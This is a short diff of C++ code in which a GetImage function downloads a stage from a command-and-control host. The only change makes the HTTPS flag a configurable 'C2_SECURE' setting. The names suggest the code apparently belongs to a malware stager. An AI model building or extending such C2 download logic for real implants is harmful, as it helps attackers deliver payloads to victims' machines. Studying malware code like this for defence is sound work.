@@ -11,7 +11,7 @@
 ImageInfo GetImage(const wchar_t* C2_HOST, const INTERNET_PORT C2_PORT) {
     ImageInfo image;
 
-    MyString response = HttpGet(C2_HOST, STAGE_PATH, C2_PORT, true);
+    MyString response = HttpGet(C2_HOST, STAGE_PATH, C2_PORT, C2_SECURE);
     if (response.empty()) {
         return image;
     }
